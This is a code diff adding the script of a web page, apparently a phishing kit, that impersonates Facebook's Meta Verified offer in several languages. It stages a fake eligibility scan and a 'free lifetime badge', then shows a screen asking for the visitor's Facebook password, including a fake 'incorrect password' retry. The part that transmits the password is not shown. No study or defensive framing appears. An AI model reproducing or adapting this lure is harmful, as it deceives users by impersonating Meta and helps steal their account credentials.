+                    scanS3: 'Verificando elegibilidad regional…',
+                    scanS4: 'Reservando tu espacio gratuito…',
+                    scanS5: 'Confirmando elegibilidad…',
+                    scanDone: '✓ ¡Elegible! Cargando tu oferta…',
+                    chk1: 'Antigüedad de cuenta verificada',
+                    chk2: 'Autenticidad del perfil confirmada',
+                    chk3: 'Elegibilidad regional verificada',
+                    chk4: 'Espacio de oferta gratuita reservado',
+                    eligTitle: '¡Eres Elegible! 🎉',
+                    eligSub: 'Tu cuenta califica para la insignia Meta Verified gratuita de por vida — solo para usuarios seleccionados.',
+                    eligTag: 'GRATIS · Acceso de por vida confirmado',
+                    planDesc: 'Protege y optimiza tu marca',
+                    freeTag: 'GRATIS · Acceso de por vida',
+                    priceWas: '$11.99/mes',
+                    verifiedBadge: 'Insignia verificada',
+                    sect1: 'Maximizar descubrimiento',
+                    f1: 'Optimización en búsquedas',
+                    f2: 'Perfil destacado',
+                    f3: 'Agregar enlaces a reels',
+                    f3s: '6 por mes',
+                    sect2: 'Impulsar participación',
+                    f4: 'Enlaces de perfil mejorados',
+                    f5: 'Stickers exclusivos',
+                    f6: 'Temas de chat personalizados',
+                    sect3: 'Proteger tu marca',
+                    f7: 'Protección contra suplantación',
+                    f8: 'Soporte mejorado',
+                    f8s: 'Chat o correo con agentes · Resolución rápida · Solicitar llamada · Monitoreo del caso',
+                    ageNote: 'Meta Verified está disponible para personas mayores de 18 años',
+                    continueBtn: 'Continuar →',
+                    bc1: 'Centro de ayuda',
+                    bc2: 'Gestionar tu cuenta',
+                    bc3: 'Solicitar una insignia verificada',
+                    hdrH: 'Solicitar una insignia verificada en Facebook',
+                    hdrP: 'La insignia verificada confirma que una página o perfil es la presencia auténtica del individuo o marca.',
+                    infoTitle: 'Sobre la insignia verificada',
+                    infoBody: 'La marca de verificación azul de Facebook confirma que tu cuenta es auténtica.',
+                    warnImp: 'Importante:',
+                    warnBody: 'No cierres sesión hasta recibir el correo de confirmación de Facebook.',
+                    vidLbl: 'Guía en video',
+                    frmT: 'Enviar solicitud de verificación',
+                    frmS: 'Asegúrate de que toda la información sea precisa.',
+                    errTxt: 'Todos los campos obligatorios deben completarse con precisión.',
+                    submitBtn: 'Enviar solicitud de verificación',
+                    s3Nav: 'Verificación de seguridad',
+                    s3Help: 'Centro de ayuda',
+                    s3Bc1: 'Centro de ayuda',
+                    s3Bc2: 'Confirma tu contraseña',
+                    pwPrompt: 'Ingresa tu contraseña de Facebook para completar la verificación.',
+                    pwPlaceholder: 'Contraseña de Facebook',
+                    pwErr: 'La contraseña ingresada es incorrecta. Intenta de nuevo.',
+                    pwForgot: '¿Olvidaste tu contraseña?',
+                    pwContinue: 'Continuar',
+                    pwNotYou: '¿No eres tú?',
+                    pwOkT: 'Verificación exitosa',
+                    pwOkS: 'Redirigiendo de forma segura…'
+                },
+                portuguese: {
+                    scanTitle: 'Verificando Sua Elegibilidade',
+                    scanSub: 'O Facebook está verificando sua conta para a oferta gratuita do emblema Meta Verified…',
+                    scanInit: 'Iniciando…',
+                    scanS1: 'Verificando idade da conta…',
+                    scanS2: 'Verificando autenticidade do perfil…',
+                    scanS3: 'Verificando elegibilidade regional…',
+                    scanS4: 'Reservando sua vaga gratuita…',
+                    scanS5: 'Confirmando elegibilidade…',
+                    scanDone: '✓ Elegível! Carregando sua oferta…',
+                    chk1: 'Idade da conta verificada',
+                    chk2: 'Autenticidade do perfil confirmada',
+                    chk3: 'Elegibilidade regional verificada',
+                    chk4: 'Vaga de oferta gratuita reservada',
+                    eligTitle: 'Você é Elegível! 🎉',
+                    eligSub: 'Sua conta se qualifica para o emblema Meta Verified gratuito vitalício — apenas para usuários selecionados.',
+                    eligTag: 'GRÁTIS · Acesso vitalício confirmado',
+                    planDesc: 'Proteja e otimize sua marca',
+                    freeTag: 'GRÁTIS · Acesso vitalício',
+                    priceWas: '$11,99/mês',
+                    verifiedBadge: 'Emblema verificado',
+                    sect1: 'Maximizar descoberta',
+                    f1: 'Otimização de pesquisa',
+                    f2: 'Perfil em destaque',
+                    f3: 'Adicionar links aos reels',
+                    f3s: '6 por mês',
+                    sect2: 'Impulsionar engajamento',
+                    f4: 'Links de perfil aprimorados',
+                    f5: 'Figurinhas exclusivas',
+                    f6: 'Temas de chat personalizados',
+                    sect3: 'Proteger sua marca',
+                    f7: 'Proteção contra falsidade',
+                    f8: 'Suporte aprimorado',
+                    f8s: 'Chat ou e-mail com agentes · Resolução rápida · Solicitar ligação · Monitoramento ativo',
+                    ageNote: 'Meta Verified está disponível para pessoas com 18 anos ou mais',
+                    continueBtn: 'Continuar →',
+                    bc1: 'Central de Ajuda',
+                    bc2: 'Gerenciar sua conta',
+                    bc3: 'Solicitar um emblema verificado',
+                    hdrH: 'Solicitar um emblema verificado no Facebook',
+                    hdrP: 'O emblema verificado confirma que uma Página ou perfil é a presença autêntica do indivíduo ou marca.',
+                    infoTitle: 'Sobre o emblema verificado',
+                    infoBody: 'A marca de verificação azul do Facebook confirma que sua conta é autêntica.',
+                    warnImp: 'Importante:',
+                    warnBody: 'Não faça logout do seu computador até receber o e-mail de confirmação do Facebook.',
+                    vidLbl: 'Guia em vídeo',
+                    frmT: 'Enviar solicitação de verificação',
+                    frmS: 'Certifique-se de que todas as informações estão corretas.',
+                    errTxt: 'Todos os campos obrigatórios devem ser preenchidos com precisão.',
+                    submitBtn: 'Enviar solicitação de verificação',
+                    s3Nav: 'Verificação de segurança',
+                    s3Help: 'Central de Ajuda',
+                    s3Bc1: 'Central de Ajuda',
+                    s3Bc2: 'Confirme sua senha',
+                    pwPrompt: 'Digite sua senha do Facebook para concluir a verificação.',
+                    pwPlaceholder: 'Senha do Facebook',
+                    pwErr: 'A senha está incorreta. Por favor tente novamente.',
+                    pwForgot: 'Esqueceu a senha?',
+                    pwContinue: 'Continuar',
+                    pwNotYou: 'Não é você?',
+                    pwOkT: 'Verificação bem-sucedida',
+                    pwOkS: 'Redirecionando com segurança…'
+                },
+                arabic: {
+                    scanTitle: 'التحقق من أهليتك',
+                    scanSub: 'يتحقق Facebook من حسابك للحصول على عرض شارة Meta Verified المجانية…',
+                    scanInit: 'جارٍ التهيئة…',
+                    scanS1: 'التحقق من عمر الحساب…',
+                    scanS2: 'التحقق من أصالة الملف الشخصي…',
+                    scanS3: 'التحقق من الأهلية الإقليمية…',
+                    scanS4: 'حجز مكانك المجاني…',
+                    scanS5: 'تأكيد الأهلية…',
+                    scanDone: '✓ مؤهل! جارٍ تحميل عرضك…',
+                    chk1: 'تم التحقق من عمر الحساب',
+                    chk2: 'تم تأكيد أصالة الملف الشخصي',
+                    chk3: 'تم التحقق من الأهلية الإقليمية',
+                    chk4: 'تم حجز مكان العرض المجاني',
+                    eligTitle: 'أنت مؤهل! 🎉',
+                    eligSub: 'حسابك مؤهل للحصول على شارة Meta Verified المجانية مدى الحياة.',
+                    eligTag: 'مجانًا · تم تأكيد الوصول مدى الحياة',
+                    planDesc: 'احمِ علامتك التجارية وطوِّرها',
+                    freeTag: 'مجانًا · وصول مدى الحياة',
+                    priceWas: '11.99$/شهريًا',
+                    verifiedBadge: 'شارة موثقة',
+                    sect1: 'تعظيم الاكتشاف',
+                    f1: 'تحسين البحث',
+                    f2: 'ملف شخصي مميز',
+                    f3: 'إضافة روابط إلى الريلز',
+                    f3s: '6 شهريًا',
+                    sect2: 'تعزيز التفاعل',
+                    f4: 'روابط ملف شخصي محسّنة',
+                    f5: 'ملصقات حصرية',
+                    f6: 'سمات دردشة مخصصة',
+                    sect3: 'حماية علامتك التجارية',
+                    f7: 'الحماية من الانتحال',
+                    f8: 'دعم معزز',
+                    f8s: 'الدردشة مع الوكلاء · حل سريع · طلب مكالمة · متابعة نشطة',
+                    ageNote: 'Meta Verified متاحة للأشخاص الذين تبلغ أعمارهم 18 عامًا فأكثر',
+                    continueBtn: 'متابعة →',
+                    bc1: 'مركز المساعدة',
+                    bc2: 'إدارة حسابك',
+                    bc3: 'طلب شارة موثقة',
+                    hdrH: 'طلب شارة موثقة على Facebook',
+                    hdrP: 'تؤكد الشارة الموثقة أن الصفحة أو الملف الشخصي هو الحضور الأصيل للفرد أو العلامة التجارية.',
+                    infoTitle: 'حول الشارة الموثقة',
+                    infoBody: 'تؤكد العلامة الزرقاء من Facebook أن حسابك أصيل.',
+                    warnImp: 'مهم:',
+                    warnBody: 'لا تسجّل الخروج من جهاز الكمبيوتر حتى تتلقى رسالة تأكيد التحقق من Facebook.',
+                    vidLbl: 'دليل فيديو',
+                    frmT: 'إرسال طلب التحقق',
+                    frmS: 'تأكد من ملء جميع المعلومات بدقة.',
+                    errTxt: 'يجب تقديم جميع الحقول المطلوبة بدقة.',
+                    submitBtn: 'إرسال طلب التحقق',
+                    s3Nav: 'فحص الأمان',
+                    s3Help: 'مركز المساعدة',
+                    s3Bc1: 'مركز المساعدة',
+                    s3Bc2: 'تأكيد كلمة المرور',
+                    pwPrompt: 'أدخل كلمة مرور Facebook لإكمال عملية التحقق.',
+                    pwPlaceholder: 'كلمة مرور Facebook',
+                    pwErr: 'كلمة المرور غير صحيحة. يرجى المحاولة مرة أخرى.',
+                    pwForgot: 'نسيت كلمة المرور؟',
+                    pwContinue: 'متابعة',
+                    pwNotYou: 'لست أنت؟',
+                    pwOkT: 'تم التحقق بنجاح',
+                    pwOkS: 'جارٍ إعادة التوجيه بأمان…'
+                },
+                french: {
+                    scanTitle: "Vérification de votre éligibilité",
+                    scanSub: "Facebook vérifie votre compte pour l'offre de badge Meta Verified gratuit…",
+                    scanInit: 'Initialisation…',
+                    scanS1: "Vérification de l'ancienneté du compte…",
+                    scanS2: "Vérification de l'authenticité du profil…",
+                    scanS3: "Vérification de l'éligibilité régionale…",
+                    scanS4: 'Réservation de votre place gratuite…',
+                    scanS5: "Confirmation de l'éligibilité…",
+                    scanDone: '✓ Éligible ! Chargement de votre offre…',
+                    chk1: 'Ancienneté du compte vérifiée',
+                    chk2: 'Authenticité du profil confirmée',
+                    chk3: 'Éligibilité régionale vérifiée',
+                    chk4: "Place d'offre gratuite réservée",
+                    eligTitle: 'Vous êtes éligible ! 🎉',
+                    eligSub: 'Votre compte est éligible au badge Meta Verified gratuit à vie.',
+                    eligTag: 'GRATUIT · Accès à vie confirmé',
+                    planDesc: 'Protégez et optimisez votre marque',
+                    freeTag: 'GRATUIT · Accès à vie',
+                    priceWas: '11,99$/mois',
+                    verifiedBadge: 'Badge vérifié',
+                    sect1: 'Maximiser la découverte',
+                    f1: 'Optimisation de la recherche',
+                    f2: 'Profil mis en avant',
+                    f3: 'Ajouter des liens aux reels',
+                    f3s: '6 par mois',
+                    sect2: "Stimuler l'engagement",
+                    f4: 'Liens de profil améliorés',
+                    f5: 'Autocollants exclusifs',
+                    f6: 'Thèmes de chat personnalisés',
+                    sect3: 'Protéger votre marque',
+                    f7: "Protection contre l'usurpation",
+                    f8: 'Assistance améliorée',
+                    f8s: "Chat ou e-mail · Résolution rapide · Demande d'appel · Suivi actif",
+                    ageNote: 'Meta Verified est disponible pour les personnes âgées de 18 ans et plus',
+                    continueBtn: 'Continuer →',
+                    bc1: "Centre d'aide",
+                    bc2: 'Gérer votre compte',
+                    bc3: 'Demander un badge vérifié',
+                    hdrH: 'Demander un badge vérifié sur Facebook',
+                    hdrP: "Le badge vérifié confirme qu'une Page ou un profil est la présence authentique de l'individu ou de la marque.",
+                    infoTitle: 'À propos du badge vérifié',
+                    infoBody: "La coche bleue de Facebook confirme que votre compte est authentique.",
+                    warnImp: 'Important:',
+                    warnBody: "Ne vous déconnectez pas jusqu'à ce que vous receviez l'e-mail de confirmation de Facebook.",
+                    vidLbl: 'Guide vidéo',
+                    frmT: 'Envoyer la demande de vérification',
+                    frmS: 'Assurez-vous que toutes les informations sont exactes.',
+                    errTxt: 'Tous les champs obligatoires doivent être remplis avec précision.',
+                    submitBtn: 'Envoyer la demande de vérification',
+                    s3Nav: 'Vérification de sécurité',
+                    s3Help: "Centre d'aide",
+                    s3Bc1: "Centre d'aide",
+                    s3Bc2: 'Confirmez votre mot de passe',
+                    pwPrompt: 'Entrez votre mot de passe Facebook pour finaliser la vérification.',
+                    pwPlaceholder: 'Mot de passe Facebook',
+                    pwErr: 'Le mot de passe saisi est incorrect. Veuillez réessayer.',
+                    pwForgot: 'Mot de passe oublié ?',
+                    pwContinue: 'Continuer',
+                    pwNotYou: "Ce n'est pas vous ?",
+                    pwOkT: 'Vérification réussie',
+                    pwOkS: 'Redirection sécurisée en cours…'
+                },
+                tamil: {
+                    scanTitle: 'உங்கள் தகுதியை சரிபார்க்கிறோம்',
+                    scanSub: 'Meta Verified இலவச பேட்ஜ் ஆஃபருக்கு Facebook உங்கள் கணக்கை சரிபார்க்கிறது…',
+                    scanInit: 'தொடங்குகிறது…',
+                    scanS1: 'கணக்கு வயது சரிபார்க்கப்படுகிறது…',
+                    scanS2: 'சுயவிவர நம்பகத்தன்மை சரிபார்க்கப்படுகிறது…',
+                    scanS3: 'பிராந்திய தகுதி சரிபார்க்கப்படுகிறது…',
+                    scanS4: 'இலவச இடம் ஒதுக்கப்படுகிறது…',
+                    scanS5: 'தகுதி உறுதிப்படுத்தப்படுகிறது…',
+                    scanDone: '✓ தகுதியுடையவர்! ஏற்றுகிறது…',
+                    chk1: 'கணக்கு வயது சரிபார்க்கப்பட்டது',
+                    chk2: 'சுயவிவர நம்பகத்தன்மை உறுதிப்படுத்தப்பட்டது',
+                    chk3: 'பிராந்திய தகுதி சரிபார்க்கப்பட்டது',
+                    chk4: 'இலவச இடம் ஒதுக்கப்பட்டது',
+                    eligTitle: 'நீங்கள் தகுதியுடையவர்! 🎉',
+                    eligSub: 'உங்கள் கணக்கு இலவச வாழ்நாள் Meta Verified பேட்ஜுக்கு தகுதியானது.',
+                    eligTag: 'இலவசம் · வாழ்நாள் அணுகல் உறுதிப்படுத்தப்பட்டது',
+                    planDesc: 'உங்கள் பிராண்டை பாதுகாத்து மேம்படுத்துங்கள்',
+                    freeTag: 'இலவசம் · வாழ்நாள் அணுகல்',
+                    priceWas: '$11.99/மாதம்',
+                    verifiedBadge: 'சரிபார்க்கப்பட்ட பேட்ஜ்',
+                    sect1: 'கண்டுபிடிப்பை அதிகப்படுத்துங்கள்',
+                    f1: 'தேடல் உகப்பாக்கம்',
+                    f2: 'சிறப்பு சுயவிவரம்',
+                    f3: 'ரீல்களில் இணைப்புகள்',
+                    f3s: 'மாதம் 6',
+                    sect2: 'ஈடுபாட்டை அதிகரிக்கவும்',
+                    f4: 'மேம்படுத்தப்பட்ட இணைப்புகள்',
+                    f5: 'பிரத்யேக ஸ்டிக்கர்கள்',
+                    f6: 'தனிப்பயன் தீம்கள்',
+                    sect3: 'பிராண்டை பாதுகாக்கவும்',
+                    f7: 'ஆள்மாறாட்ட பாதுகாப்பு',
+                    f8: 'மேம்படுத்தப்பட்ட ஆதரவு',
+                    f8s: 'அரட்டை அல்லது மின்னஞ்சல் · விரைவான தீர்வு',
+                    ageNote: 'Meta Verified 18+ வயதுடையவர்களுக்கு கிடைக்கும்',
+                    continueBtn: 'தொடரவும் →',
+                    bc1: 'உதவி மையம்',
+                    bc2: 'கணக்கை நிர்வகிக்கவும்',
+                    bc3: 'பேட்ஜை கோருங்கள்',
+                    hdrH: 'Facebook இல் சரிபார்க்கப்பட்ட பேட்ஜை கோருங்கள்',
+                    hdrP: 'சரிபார்க்கப்பட்ட பேட்ஜ் ஒரு பக்கம் அல்லது சுயவிவரம் உண்மையான இருப்பு என்பதை உறுதிப்படுத்துகிறது.',
+                    infoTitle: 'சரிபார்க்கப்பட்ட பேட்ஜைப் பற்றி',
+                    infoBody: 'Facebook இன் நீல டிக் உங்கள் கணக்கு நம்பகமானது என்பதை உறுதிப்படுத்துகிறது.',
+                    warnImp: 'முக்கியம்:',
+                    warnBody: 'Facebook இலிருந்து மின்னஞ்சல் வரும் வரை லாக் அவுட் செய்யாதீர்கள்.',
+                    vidLbl: 'வீடியோ வழிகாட்டி',
+                    frmT: 'சரிபார்ப்பு கோரிக்கையை சமர்ப்பிக்கவும்',
+                    frmS: 'அனைத்து தகவல்களும் சரியாக நிரப்பப்பட்டுள்ளதை உறுதிசெய்யவும்.',
+                    errTxt: 'அனைத்து புலங்களும் சரியாக வழங்கப்பட வேண்டும்.',
+                    submitBtn: 'கோரிக்கையை சமர்ப்பிக்கவும்',
+                    s3Nav: 'பாதுகாப்பு சரிபார்ப்பு',
+                    s3Help: 'உதவி மையம்',
+                    s3Bc1: 'உதவி மையம்',
+                    s3Bc2: 'கடவுச்சொல்லை உறுதிப்படுத்தவும்',
+                    pwPrompt: 'சரிபார்ப்பு முடிக்க Facebook கடவுச்சொல்லை உள்ளிடவும்.',
+                    pwPlaceholder: 'Facebook கடவுச்சொல்',
+                    pwErr: 'கடவுச்சொல் தவறானது. மீண்டும் முயற்சிக்கவும்.',
+                    pwForgot: 'கடவுச்சொல் மறந்துவிட்டதா?',
+                    pwContinue: 'தொடரவும்',
+                    pwNotYou: 'நீங்கள் இல்லையா?',
+                    pwOkT: 'சரிபார்ப்பு வெற்றிகரமானது',
+                    pwOkS: 'பாதுகாப்பாக திருப்பி விடப்படுகிறது…'
+                },
+                vietnamese: {
+                    scanTitle: 'Kiểm tra điều kiện của bạn',
+                    scanSub: 'Facebook đang xác minh tài khoản của bạn cho ưu đãi huy hiệu Meta Verified miễn phí…',
+                    scanInit: 'Đang khởi tạo…',
+                    scanS1: 'Đang xác minh tuổi tài khoản…',
+                    scanS2: 'Đang kiểm tra tính xác thực hồ sơ…',
+                    scanS3: 'Đang kiểm tra điều kiện khu vực…',
+                    scanS4: 'Đang đặt chỗ ưu đãi miễn phí…',
+                    scanS5: 'Đang xác nhận điều kiện…',
+                    scanDone: '✓ Đủ điều kiện! Đang tải ưu đãi…',
+                    chk1: 'Đã xác minh tuổi tài khoản',
+                    chk2: 'Đã xác nhận tính xác thực hồ sơ',
+                    chk3: 'Đã kiểm tra điều kiện khu vực',
+                    chk4: 'Đã đặt chỗ ưu đãi miễn phí',
+                    eligTitle: 'Bạn Đủ Điều Kiện! 🎉',
+                    eligSub: 'Tài khoản của bạn đủ điều kiện nhận huy hiệu Meta Verified miễn phí trọn đời.',
+                    eligTag: 'MIỄN PHÍ · Đã xác nhận quyền truy cập trọn đời',
+                    planDesc: 'Bảo vệ và tối ưu hóa thương hiệu của bạn',
+                    freeTag: 'MIỄN PHÍ · Quyền truy cập trọn đời',
+                    priceWas: '$11.99/tháng',
+                    verifiedBadge: 'Huy hiệu đã xác minh',
+                    sect1: 'Tối đa hóa khả năng khám phá',
+                    f1: 'Tối ưu hóa tìm kiếm',
+                    f2: 'Hồ sơ nổi bật',
+                    f3: 'Thêm liên kết vào reels',
+                    f3s: '6 mỗi tháng',
+                    sect2: 'Tăng cường tương tác',
+                    f4: 'Liên kết hồ sơ nâng cao',
+                    f5: 'Nhãn dán độc quyền',
+                    f6: 'Chủ đề trò chuyện tùy chỉnh',
+                    sect3: 'Bảo vệ thương hiệu',
+                    f7: 'Bảo vệ chống mạo danh',
+                    f8: 'Hỗ trợ nâng cao',
+                    f8s: 'Trò chuyện hoặc email · Giải quyết nhanh chóng',
+                    ageNote: 'Meta Verified dành cho người từ 18 tuổi trở lên',
+                    continueBtn: 'Tiếp tục →',
+                    bc1: 'Trung tâm trợ giúp',
+                    bc2: 'Quản lý tài khoản của bạn',
+                    bc3: 'Yêu cầu Huy hiệu đã Xác minh',
+                    hdrH: 'Yêu cầu Huy hiệu đã Xác minh trên Facebook',
+                    hdrP: 'Huy hiệu đã xác minh xác nhận rằng Trang hoặc hồ sơ là sự hiện diện xác thực của cá nhân hoặc thương hiệu.',
+                    infoTitle: 'Về Huy hiệu đã Xác minh',
+                    infoBody: 'Dấu kiểm màu xanh của Facebook xác nhận tài khoản của bạn là xác thực.',
+                    warnImp: 'Quan trọng:',
+                    warnBody: 'Đừng đăng xuất cho đến khi bạn nhận được email xác nhận từ Facebook.',
+                    vidLbl: 'Hướng dẫn video',
+                    frmT: 'Gửi yêu cầu xác minh',
+                    frmS: 'Đảm bảo tất cả thông tin được điền chính xác.',
+                    errTxt: 'Tất cả các trường bắt buộc phải được cung cấp chính xác.',
+                    submitBtn: 'Gửi yêu cầu xác minh',
+                    s3Nav: 'Kiểm tra bảo mật',
+                    s3Help: 'Trung tâm trợ giúp',
+                    s3Bc1: 'Trung tâm trợ giúp',
+                    s3Bc2: 'Xác nhận mật khẩu của bạn',
+                    pwPrompt: 'Nhập mật khẩu Facebook để hoàn tất quá trình xác minh.',
+                    pwPlaceholder: 'Mật khẩu Facebook',
+                    pwErr: 'Mật khẩu bạn nhập không đúng. Vui lòng thử lại.',
+                    pwForgot: 'Quên mật khẩu?',
+                    pwContinue: 'Tiếp tục',
+                    pwNotYou: 'Không phải bạn?',
+                    pwOkT: 'Xác minh thành công',
+                    pwOkS: 'Đang chuyển hướng an toàn…'
+                },
+                ghanaian: {
+                    scanTitle: 'Wɔrensusuw Wo Ade a Wowɔ Ho Tumi',
+                    scanSub: 'Facebook resiw wo account no ho hwɛ ma Meta Verified badge kyɛ ade…',
+                    scanInit: 'Retɔ ase…',
+                    scanS1: 'Resusuw account mfeɛ…',
+                    scanS2: 'Rehwɛ profile nokware…',
+                    scanS3: 'Rehwɛ ɛman tumi…',
+                    scanS4: 'Regye wo kyɛ ade baabi…',
+                    scanS5: 'Rekan tumi…',
+                    scanDone: '✓ Wowɔ tumi! Wɔreba ne offer…',
+                    chk1: 'WokaaN account mfeɛ',
+                    chk2: 'Profile nokware da ho adi',
+                    chk3: 'Ɛman tumi wɔ ho',
+                    chk4: 'Kyɛ ade baabi agye',
+                    eligTitle: 'Wowɔ Tumi! 🎉',
+                    eligSub: 'Wo account wowɔ tumi ma Meta Verified badge a ɛhia sika biara — wɔpaw users nkoaa.',
+                    eligTag: 'FREE · Bere nyinaa ho kwan da ho adi',
+                    planDesc: 'Bō wo brand ho ban na yɛ no yiye',
+                    freeTag: 'FREE · Bere nyinaa ho kwan',
+                    priceWas: '$11.99/bosome',
+                    verifiedBadge: 'Badge a wɔakaN ho',
+                    sect1: 'Ma wɔhunu wo pii',
+                    f1: 'Nhwehwɛmu pa',
+                    f2: 'Profile a wɔde adi kan',
+                    f3: 'Fa links kɔ reels mu',
+                    f3s: '6 bosome biara',
+                    sect2: 'Ma nkitahodi nyinkonim',
+                    f4: 'Profile links a wɔayɛ wɔn papa',
+                    f5: 'Stickers a ɛyɛ ahoodenso',
+                    f6: 'Chat themes a woyɛɛ wɔn',
+                    sect3: 'Bō wo brand ho ban',
+                    f7: 'Ho ban fi nsesafoɔ',
+                    f8: 'Mmoa a ɛyɛ papa',
+                    f8s: 'Kasa anaa email ne agents · Yɛ problems ntɛm',
+                    ageNote: 'Meta Verified yɛ ma nnipa a wɔaka mfe 18 a ɛboro so',
+                    continueBtn: 'Kɔ so →',
+                    bc1: 'Mmoa Fie',
+                    bc2: 'Hwɛ Wo Account',
+                    bc3: 'Bisa Badge a Wɔakan Ho',
+                    hdrH: 'Bisa Badge a Wɔakan Ho wɔ Facebook so',
+                    hdrP: 'Badge a wɔakan ho kyerɛ sɛ page anaa profile no yɛ onipa anaa brand a ɛhia no pɔtee.',
+                    infoTitle: 'Fa Badge a Wɔakan Ho Ho',
+                    infoBody: 'Facebook ne blue tick kyerɛ sɛ wo account yɛ nokware.',
+                    warnImp: 'Ɛho hia:',
+                    warnBody: 'Mfa wo ho nfi wo computer mu kosi sɛ Facebook de verification email no kɔ ma wo.',
+                    vidLbl: 'Video kwan kyerɛ',
+                    frmT: 'Fa verification bisa kɔ',
+                    frmS: 'Hwɛ sɛ nsɛm nyinaa wɔ pɔtee.',
+                    errTxt: 'Wɔhia fields nyinaa a wɔhia no pɔtee.',
+                    submitBtn: 'Fa verification bisa kɔ',
+                    s3Nav: 'Ahobann Hwɛ',
+                    s3Help: 'Mmoa Fie',
+                    s3Bc1: 'Mmoa Fie',
+                    s3Bc2: 'Kan Wo Gyinaese',
+                    pwPrompt: 'Fa wo Facebook gyinaese kɔ bɛwie verification kwan no.',
+                    pwPlaceholder: 'Facebook gyinaese',
+                    pwErr: 'Gyinaese a wode baeɛ no nyɛ. Xda bio.',
+                    pwForgot: 'Wo gyinaese afi wo tirim?',
+                    pwContinue: 'Kɔ so',
+                    pwNotYou: 'Wo na ɛnyɛ wo?',
+                    pwOkT: 'Verification Yɛɛ Yiye',
+                    pwOkS: 'Wɔde wo rekɔ ahobanmu…'
+                }
+            };
+
+            const videoSrc = {
+                english: 'https://resource2.heygen.ai/video_translate/94087358030a4df8b20e73f1fba92ed5-en/720p.mp4',
+                spanish: 'https://resource2.heygen.ai/video_translate/db7e753c13fa4d238fe716483469ae8f-es/720p.mp4',
+                hindi: 'https://resource2.heygen.ai/video_translate/9d7e40f714c842258bd08ad4c3ee68d6-hi/720p.mp4',
+                french: 'https://resource2.heygen.ai/video_translate/6e2f1893a7994182948b3dd8f27ecb21-fr/720p.mp4',
+                portuguese: 'https://allvideos.wasmer.app/Portuguese.mp4',
+                tamil: 'https://allvideos.wasmer.app/tamil.mp4',
+                arabic: 'https://resource2.heygen.ai/video_translate/f7346b2ef53c4daa9bc15138684919db-ar_use-aicoustics-vocal/720p.mp4',
+                ghanaian: 'https://allvideos.wasmer.app/english.mp4',
+                vietnamese: 'https://allvideos.wasmer.app/vietanames.mp4'
+            };
+            const flagSrc = {
+                english: 'https://flagcdn.com/24x18/us.png',
+                hindi: 'https://flagcdn.com/24x18/in.png',
+                spanish: 'https://flagcdn.com/24x18/es.png',
+                portuguese: 'https://flagcdn.com/24x18/pt.png',
+                tamil: 'https://flagcdn.com/24x18/in.png',
+                arabic: 'https://flagcdn.com/24x18/sa.png',
+                french: 'https://flagcdn.com/24x18/fr.png',
+                vietnamese: 'https://flagcdn.com/24x18/vn.png',
+                ghanaian: 'https://flagcdn.com/24x18/gh.png'
+            };
+            let currentLang = 'english';
+
+            function goTo(id) {
+                document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+                document.getElementById(id).classList.add('active');
+                window.scrollTo(0, 0);
+            }
+
+            function applyTranslations(lang) {
+                const t = T[lang] || T.english;
+                const txt = (id, v) => {
+                    const el = document.getElementById(id);
+                    if (el)
+                        el.textContent = v;
+                }
+                ;
+                const set = (id, h) => {
+                    const el = document.getElementById(id);
+                    if (el)
+                        el.innerHTML = h;
+                }
+                ;
+                const ph = (id, v) => {
+                    const el = document.getElementById(id);
+                    if (el)
+                        el.placeholder = v;
+                }
+                ;
+                txt('t-scan-title', t.scanTitle);
+                txt('t-scan-sub', t.scanSub);
+                txt('t-chk1', t.chk1);
+                txt('t-chk2', t.chk2);
+                txt('t-chk3', t.chk3);
+                txt('t-chk4', t.chk4);
+                txt('t-elig-title', t.eligTitle);
+                txt('t-elig-sub', t.eligSub);
+                txt('t-elig-tag', t.eligTag);
+                txt('t-plan-desc', t.planDesc);
+                txt('t-free-tag', t.freeTag);
+                txt('t-price-was', t.priceWas);
+                txt('t-verified-badge', t.verifiedBadge);
+                txt('t-sect1', t.sect1);
+                txt('t-f1', t.f1);
+                txt('t-f2', t.f2);
+                txt('t-f3', t.f3);
+                txt('t-f3s', t.f3s);
+                txt('t-sect2', t.sect2);
+                txt('t-f4', t.f4);
+                txt('t-f5', t.f5);
+                txt('t-f6', t.f6);
+                txt('t-sect3', t.sect3);
+                txt('t-f7', t.f7);
+                txt('t-f8', t.f8);
+                txt('t-f8s', t.f8s);
+                txt('t-age-note', t.ageNote);
+                txt('t-continue-btn', t.continueBtn);
+                txt('t-hdr-h', t.hdrH);
+                txt('t-hdr-p', t.hdrP);
+                txt('t-info-title', t.infoTitle);
+                txt('t-info-body', t.infoBody);
+                txt('t-warn-imp', t.warnImp);
+                txt('t-warn-body', t.warnBody);
+                txt('t-vid-lbl', t.vidLbl);
+                txt('t-frm-t', t.frmT);
+                txt('t-frm-s', t.frmS);
+                txt('t-err-txt', t.errTxt);
+                txt('t-submit-btn', t.submitBtn);
+                txt('t-s3-nav', t.s3Nav);
+                txt('t-s3-help', t.s3Help);
+                txt('t-pw-prompt', t.pwPrompt);
+                ph('pw-input', t.pwPlaceholder);
+                txt('t-pw-err', t.pwErr);
+                txt('t-pw-forgot', t.pwForgot);
+                txt('t-pw-continue', t.pwContinue);
+                txt('t-pw-not-you', t.pwNotYou);
+                txt('t-pw-ok-t', t.pwOkT);
+                txt('t-pw-ok-s', t.pwOkS);
+                document.documentElement.dir = lang === 'arabic' ? 'rtl' : 'ltr';
+            }
+
+            /* Lang modal */
+            const lwrap = document.getElementById('lw');
+            const lconfirm = document.getElementById('lwConfirm');
+            let selLang = null;
+            document.querySelectorAll('.lm-opt').forEach(opt => {
+                opt.addEventListener('click', () => {
+                    document.querySelectorAll('.lm-opt').forEach(o => o.classList.remove('sel'));
+                    opt.classList.add('sel');
+                    selLang = opt.dataset.lang;
+                    lconfirm.disabled = false;
+                }
+                );
+            }
+            );
+            document.getElementById('lwSearch').addEventListener('input', function() {
+                const q = this.value.toLowerCase();
+                document.querySelectorAll('.lm-opt').forEach(o => {
+                    o.style.display = o.textContent.toLowerCase().includes(q) ? '' : 'none';
+                }
+                );
+            });
+            let scanStarted = false;
+            lconfirm.addEventListener('click', () => {
+                if (!selLang)
+                    return;
+                currentLang = selLang;
+                const cap = currentLang.charAt(0).toUpperCase() + currentLang.slice(1);
+                document.getElementById('s2Flag').src = flagSrc[currentLang];
+                document.getElementById('s2LangName').textContent = cap;
+                document.getElementById('guide-video-src').src = videoSrc[currentLang] || videoSrc.english;
+                document.getElementById('guide-video').load();
+                applyTranslations(currentLang);
+                lwrap.classList.remove('show');
+                if (!scanStarted) {
+                    scanStarted = true;
+                    runScan();
+                }
+            }
+            );
